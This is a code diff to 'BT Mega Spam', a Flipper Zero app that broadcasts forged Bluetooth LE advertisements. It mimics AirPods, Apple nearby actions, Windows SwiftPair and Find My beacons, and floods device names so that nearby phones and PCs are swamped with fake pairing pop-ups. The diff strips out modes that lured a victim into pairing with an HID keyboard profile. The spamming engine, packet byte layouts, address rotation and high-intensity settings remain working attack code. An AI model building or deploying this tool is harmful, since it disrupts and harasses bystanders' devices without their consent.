@@ -1,12 +1,7 @@
-/* BT Mega Spam - BLE spammer for Flipper Zero. Single-file build.
- *
- * USE_BT_SERVICE 0 -> extra_beacon + gui + notification only.
- * USE_BT_SERVICE 1 -> plus bt service for the PAIR modes.
- *
- * Nearby-action packets carry a trailing byte after the auth tag: 0x10 for the
- * TV/HomePod family, 0x00 for phone/watch. Without it iOS drops the packet.
- * PAIR / POPUP advertises from the public address (so a tap can actually land
- * on the connectable HID profile) and stops the beacon after 12 s.
+/* BT Mega Spam - minimal-risk build.
+ * Only furi, furi_hal_bt_extra_beacon, gui and notification are used.
+ * No bt service, no gui/elements.h, no negative power enums trimmed.
+ * Get this green first, then re-add features one by one.
  */
 
 #include <furi.h>
@@ -16,17 +11,10 @@
 #include <furi_hal_random.h>
 #include <extra_beacon.h>
 #include <gui/gui.h>
-#include <gui/elements.h>
 #include <notification/notification.h>
 #include <notification/notification_messages.h>
 #include <stdio.h>
 #include <string.h>
-
-#define USE_BT_SERVICE 1
-
-#if USE_BT_SERVICE
-#include <bt/bt_service/bt.h>
-#endif
 
 #define TAG "BtMegaSpam"
 #define SPAM_MAX_PACKET 31
@@ -34,8 +22,6 @@
 #define INTENSITY_COUNT 5
 #define PAIR_HOLD_MS 700
 #define NEARBY_HOLD_MS 900
-#define POPUP_HOLD_MS 2000
-#define POPUP_WINDOW_MS 12000
 #define ADV_INTERVAL 20
 #define POPUP_MODEL 0x0E
 
@@ -48,21 +34,17 @@ typedef enum {
     ModeKindFindMy,
     ModeKindNameFlood,
     ModeKindSink,
-    ModeKindPairing,
-    ModeKindPairPopup,
 } ModeKind;
 
 typedef struct {
     const char* name;
     ModeKind kind;
     uint8_t param;
-    uint8_t trail; /* nearby: trailing byte, pair: prefix */
+    uint8_t trail;
 } SpamMode;
 
 static const SpamMode modes[SPAM_MODE_COUNT] = {
     {"ALL / SINK",        ModeKindSink,      0x00, 0x00},
-    {"PAIR / POPUP",      ModeKindPairPopup, 0x00, 0x00},
-    {"PAIR / HID",        ModeKindPairing,   0x00, 0x00},
     {"AirPods Pro",       ModeKindPair,      0x0E, 0x07},
     {"AirPods Pro 2",     ModeKindPair,      0x14, 0x07},
     {"AirPods 3",         ModeKindPair,      0x13, 0x07},
@@ -96,6 +78,8 @@ static const SpamMode modes[SPAM_MODE_COUNT] = {
     {"Windows SwiftPair", ModeKindSwiftPair, 0x00, 0x00},
     {"Find My",           ModeKindFindMy,    0x10, 0x00},
     {"Name Flood",        ModeKindNameFlood, 0x00, 0x00},
+    {"Pair card",         ModeKindPair,      0x0E, 0x07},
+    {"Pair card 2",       ModeKindPair,      0x14, 0x07},
 };
 
 static const char* flood_names[] = {
@@ -106,8 +90,6 @@ static const char* flood_names[] = {
 
 static const char* intensity_labels[INTENSITY_COUNT] = {
     "SOFT", "NORMAL", "HARD", "TURBO", "INSANE"};
-/* on-air window per packet; advertising runs at a fixed 20 ms interval,
- * so each window yields 20/15/10/6/3 events per channel */
 static const uint16_t intensity_ms[INTENSITY_COUNT] = {400, 300, 200, 120, 60};
 
 static const struct {
@@ -117,8 +99,6 @@ static const struct {
     {"MAX", GapAdvPowerLevel_6dBm},
     {"+4", GapAdvPowerLevel_4dBm},
     {"0", GapAdvPowerLevel_0dBm},
-    {"-8", GapAdvPowerLevel_Neg8_85dBm},
-    {"-20", GapAdvPowerLevel_Neg19_75dBm},
 };
 #define POWER_COUNT COUNT_OF(powers)
 
@@ -138,7 +118,6 @@ static uint8_t build_pair(uint8_t prefix, uint8_t model, uint8_t* out) {
     return sizeof(base);
 }
 
-/* 16 ff 4c 00 | 04 04 2a 00 00 00 | 0f 05 c1 <action> 60 4c 95 | 00 00 <trail> */
 static uint8_t build_nearby(uint8_t action, uint8_t trail, uint8_t* out) {
     static const uint8_t base[23] = {
         0x16, 0xFF, 0x4C, 0x00, 0x04, 0x04, 0x2A, 0x00, 0x00, 0x00, 0x0F,
@@ -243,23 +222,12 @@ static uint8_t payload_build(uint8_t mode_index, uint8_t* out) {
 
 static bool mode_is_apple(uint8_t mode_index) {
     ModeKind k = modes[mode_index].kind;
-    return k == ModeKindPair || k == ModeKindNearby || k == ModeKindPairPopup;
+    return k == ModeKindPair || k == ModeKindNearby;
 }
 
 static uint16_t mode_hold_ms(uint8_t mode_index) {
-    switch(modes[mode_index].kind) {
-    case ModeKindNearby:
-        return NEARBY_HOLD_MS;
-    case ModeKindPairPopup:
-        return POPUP_HOLD_MS;
-    default:
-        return PAIR_HOLD_MS;
-    }
-}
-
-static bool mode_is_pairing(uint8_t mode_index) {
-    ModeKind k = modes[mode_index].kind;
-    return k == ModeKindPairing || k == ModeKindPairPopup;
+    if(modes[mode_index].kind == ModeKindNearby) return NEARBY_HOLD_MS;
+    return PAIR_HOLD_MS;
 }
 
 /* ---------- state ---------- */
@@ -271,22 +239,17 @@ typedef struct {
     FuriThread* thread;
     FuriMutex* mutex;
     NotificationApp* notification;
-#if USE_BT_SERVICE
-    Bt* bt;
-#endif
 
     GapExtraBeaconConfig base_config;
 
     volatile bool running;
     volatile bool exiting;
     bool radio_ok;
-    bool pairing;
     uint8_t mode;
     uint8_t intensity;
     uint8_t power;
     uint32_t sent;
     uint32_t start_tick;
-    uint32_t popup_tick;
     uint8_t phase;
 } SpamApp;
 
@@ -356,25 +319,15 @@ static void draw_callback(Canvas* canvas, void* ctx) {
 
     bool running = app->running;
     bool radio_ok = app->radio_ok;
-    bool pairing = app->pairing;
     uint8_t mode = app->mode;
     uint8_t intensity = app->intensity;
     uint8_t power = app->power;
     uint8_t phase = app->phase;
     uint32_t sent = app->sent;
     uint32_t start_tick = app->start_tick;
-    uint32_t popup_tick = app->popup_tick;
     if(mode >= SPAM_MODE_COUNT) mode = 0;
     if(intensity >= INTENSITY_COUNT) intensity = 0;
     if(power >= POWER_COUNT) power = 0;
-
-    bool popup = modes[mode].kind == ModeKindPairPopup;
-    int32_t left_s = 0;
-    if(popup && running && popup_tick) {
-        uint32_t passed = (furi_get_tick() - popup_tick) / 1000;
-        left_s = (int32_t)POPUP_WINDOW_MS / 1000 - (int32_t)passed;
-        if(left_s < 0) left_s = 0;
-    }
 
     canvas_set_color(canvas, ColorWhite);
     canvas_draw_box(canvas, 0, 0, 128, 64);
@@ -387,69 +340,45 @@ static void draw_callback(Canvas* canvas, void* ctx) {
     draw_battery(canvas, furi_hal_power_get_pct());
     canvas_set_color(canvas, ColorBlack);
 
-    if(pairing) {
-        canvas_draw_rframe(canvas, 4, 16, 120, 22, 3);
-        canvas_set_font(canvas, FontPrimary);
-        canvas_draw_str_aligned(
-            canvas, 64, 28, AlignCenter, AlignCenter, running ? "PAIRABLE" : "PAIR MODE");
-        canvas_set_font(canvas, FontSecondary);
-        if(popup) {
-            char hint[24];
-            snprintf(hint, sizeof(hint), "tap card, %lds left", (long)left_s);
-            canvas_draw_str_aligned(canvas, 64, 35, AlignCenter, AlignCenter, hint);
-        } else {
-            canvas_draw_str_aligned(
-                canvas, 64, 35, AlignCenter, AlignCenter, "BT settings > Flipper Zero");
-        }
-        draw_text_fit(
-            canvas,
-            4,
-            47,
-            popup ? "then pair in BT settings" : "HID keyboard profile",
-            120,
-            FontSecondary);
+    if(running) draw_waves(canvas, 16, 26, phase);
+    draw_bt_rune(canvas, 16, 26);
+    if(running) {
+        canvas_draw_disc(canvas, 16, 26, 2);
     } else {
-        if(running) draw_waves(canvas, 16, 26, phase);
-        draw_bt_rune(canvas, 16, 26);
-        if(running) {
-            canvas_draw_disc(canvas, 16, 26, 2);
-        } else {
-            canvas_invert_color(canvas);
-            canvas_draw_disc(canvas, 16, 26, 2);
-            canvas_invert_color(canvas);
-        }
-
-        draw_text_fit(canvas, 32, 23, modes[mode].name, 78, FontPrimary);
-
-        char idx[12];
-        snprintf(idx, sizeof(idx), "%02u/%02u", mode + 1, SPAM_MODE_COUNT);
-        canvas_set_font(canvas, FontSecondary);
-        canvas_draw_str_aligned(canvas, 126, 33, AlignRight, AlignBottom, idx);
-
-        draw_bars(canvas, 34, 35, intensity);
-        draw_text_fit(canvas, 56, 33, intensity_labels[intensity], 36, FontSecondary);
-
-        canvas_draw_line(canvas, 3, 38, 125, 38);
-
-        char line[36];
-        if(!radio_ok) {
-            snprintf(line, sizeof(line), "BT OFF - enable in settings");
-        } else {
-            uint32_t pps = 0;
-            if(running && start_tick) {
-                uint32_t dt = (furi_get_tick() - start_tick) / 1000;
-                if(dt > 0) pps = sent / dt;
-            }
-            snprintf(
-                line, sizeof(line), "TX %s  %lup/s", powers[power].label, (unsigned long)pps);
-        }
-        draw_text_fit(canvas, 3, 47, line, 122, FontSecondary);
+        canvas_invert_color(canvas);
+        canvas_draw_disc(canvas, 16, 26, 2);
+        canvas_invert_color(canvas);
     }
 
-    elements_button_left(canvas, "mode");
-    elements_button_center(
-        canvas, pairing ? (running ? "STOP" : "PAIR") : (running ? "STOP" : "START"));
-    elements_button_right(canvas, "mode");
+    draw_text_fit(canvas, 32, 23, modes[mode].name, 78, FontPrimary);
+
+    char idx[12];
+    snprintf(idx, sizeof(idx), "%02u/%02u", mode + 1, SPAM_MODE_COUNT);
+    canvas_set_font(canvas, FontSecondary);
+    canvas_draw_str_aligned(canvas, 126, 33, AlignRight, AlignBottom, idx);
+
+    draw_bars(canvas, 34, 35, intensity);
+    draw_text_fit(canvas, 56, 33, intensity_labels[intensity], 36, FontSecondary);
+
+    canvas_draw_line(canvas, 3, 38, 125, 38);
+
+    char line[36];
+    if(!radio_ok) {
+        snprintf(line, sizeof(line), "BT OFF - enable in settings");
+    } else {
+        uint32_t pps = 0;
+        if(running && start_tick) {
+            uint32_t dt = (furi_get_tick() - start_tick) / 1000;
+            if(dt > 0) pps = sent / dt;
+        }
+        snprintf(line, sizeof(line), "TX %s  %lup/s", powers[power].label, (unsigned long)pps);
+    }
+    draw_text_fit(canvas, 3, 47, line, 122, FontSecondary);
+
+    canvas_set_font(canvas, FontSecondary);
+    canvas_draw_str(canvas, 3, 62, "< mode");
+    canvas_draw_str_aligned(canvas, 64, 62, AlignCenter, AlignBottom, running ? "STOP" : "START");
+    canvas_draw_str_aligned(canvas, 125, 62, AlignRight, AlignBottom, "mode >");
 
     furi_mutex_release(app->mutex);
 }
@@ -482,8 +411,6 @@ static int32_t spam_thread(void* ctx) {
     uint32_t rebuild_at = 0;
     bool built = false;
     uint32_t fails = 0;
-    uint32_t popup_start = 0;
-    bool popup_done = false;
 
     while(app->running) {
         uint8_t intensity = app->intensity;
@@ -493,7 +420,6 @@ static int32_t spam_thread(void* ctx) {
         furi_mutex_acquire(app->mutex, FuriWaitForever);
         uint8_t mode = app->mode;
         uint8_t power = app->power;
-        bool pairing = app->pairing;
         furi_mutex_release(app->mutex);
         if(mode >= SPAM_MODE_COUNT) mode = 0;
         if(power >= POWER_COUNT) power = 0;
@@ -503,31 +429,13 @@ static int32_t spam_thread(void* ctx) {
         cfg.max_adv_interval_ms = ADV_INTERVAL;
 
         uint32_t now = furi_get_tick();
+        bool apple = mode_is_apple(mode);
 
-        if(pairing) {
-            /* card phase: fixed public address so a tap can reach the profile,
-             * then hand the radio over to the link after the window */
-            if(popup_start == 0) popup_start = now;
-            cfg.address_type = GapAddressTypePublic;
-            if(!popup_done && (now - popup_start) > POPUP_WINDOW_MS) {
-                popup_done = true;
-                if(furi_hal_bt_extra_beacon_is_active()) furi_hal_bt_extra_beacon_stop();
-                furi_thread_flags_wait(1, FuriFlagWaitAny, 200);
-                continue;
-            }
-            if(!built) {
-                len = build_pair(0x07, POPUP_MODEL, packet);
-                built = true;
-            }
-        } else {
-            cfg.address_type = GapAddressTypeRandom;
-            bool apple = mode_is_apple(mode);
-            if(!built || !apple || now >= rebuild_at) {
-                make_random_address(cfg.address);
-                len = payload_build(mode, packet);
-                built = true;
-                rebuild_at = now + mode_hold_ms(mode);
-            }
+        if(!built || !apple || now >= rebuild_at) {
+            make_random_address(cfg.address);
+            len = payload_build(mode, packet);
+            built = true;
+            rebuild_at = now + mode_hold_ms(mode);
         }
 
         if(beacon_send(&cfg, packet, len)) {
@@ -556,38 +464,14 @@ static int32_t spam_thread(void* ctx) {
 static void start_spam(SpamApp* app) {
     if(app->running) return;
     if(!app->radio_ok) {
-        notification_message(app->notification, &sequence_error);
+        notification_message(app->notification, &sequence_single_vibro);
         return;
     }
-
     app->sent = 0;
     app->start_tick = furi_get_tick();
-    app->popup_tick = furi_get_tick();
     app->running = true;
-
-    bool popup = modes[app->mode].kind == ModeKindPairPopup;
-
-    if(mode_is_pairing(app->mode)) {
-        if(furi_hal_bt_extra_beacon_is_active()) furi_hal_bt_extra_beacon_stop();
-        app->pairing = true;
-#if USE_BT_SERVICE
-        bt_set_profile(app->bt, BtProfileHidKeyboard);
-#endif
-        if(popup) {
-            app->thread = furi_thread_alloc_ex("BtMegaSpam", 3072, spam_thread, app);
-            furi_thread_start(app->thread);
-        }
-    } else {
-#if USE_BT_SERVICE
-        if(app->pairing) {
-            bt_set_profile(app->bt, BtProfileSerial);
-            app->pairing = false;
-        }
-#endif
-        app->thread = furi_thread_alloc_ex("BtMegaSpam", 3072, spam_thread, app);
-        furi_thread_start(app->thread);
-    }
-
+    app->thread = furi_thread_alloc_ex("BtMegaSpam", 3072, spam_thread, app);
+    furi_thread_start(app->thread);
     notification_message(app->notification, &sequence_display_backlight_enforce_on);
     notification_message(app->notification, &sequence_blink_start_cyan);
 }
@@ -595,7 +479,6 @@ static void start_spam(SpamApp* app) {
 static void stop_spam(SpamApp* app) {
     if(!app->running) return;
     app->running = false;
-
     if(app->thread) {
         furi_thread_flags_set(furi_thread_get_id(app->thread), 1);
         furi_thread_join(app->thread);
@@ -603,16 +486,6 @@ static void stop_spam(SpamApp* app) {
         app->thread = NULL;
     }
     if(furi_hal_bt_extra_beacon_is_active()) furi_hal_bt_extra_beacon_stop();
-
-#if USE_BT_SERVICE
-    if(app->pairing) {
-        app->pairing = false;
-        bt_set_profile(app->bt, BtProfileSerial);
-    }
-#else
-    app->pairing = false;
-#endif
-
     notification_message(app->notification, &sequence_blink_stop);
     notification_message(app->notification, &sequence_display_backlight_enforce_auto);
 }
@@ -727,14 +600,7 @@ int32_t bt_mega_spam_app(void* p) {
     memset(app, 0, sizeof(SpamApp));
     app->mutex = furi_mutex_alloc(FuriMutexTypeNormal);
 
-#if USE_BT_SERVICE
-    app->bt = furi_record_open(RECORD_BT);
-    furi_hal_bt_ensure_c2_mode(BleGlueC2ModeStack);
     app->radio_ok = furi_hal_bt_is_alive();
-    if(app->radio_ok) bt_disconnect(app->bt);
-#else
-    app->radio_ok = furi_hal_bt_is_alive();
-#endif
 
     app->base_config.adv_channel_map = GapAdvChannelMapAll;
     app->base_config.adv_power_level = GapAdvPowerLevel_6dBm;
@@ -778,9 +644,6 @@ int32_t bt_mega_spam_app(void* p) {
     furi_hal_bt_extra_beacon_set_data(prev_data, prev_len);
     if(prev_active) furi_hal_bt_extra_beacon_start();
 
-#if USE_BT_SERVICE
-    furi_record_close(RECORD_BT);
-#endif
     furi_mutex_free(app->mutex);
     free(app);
     return 0;
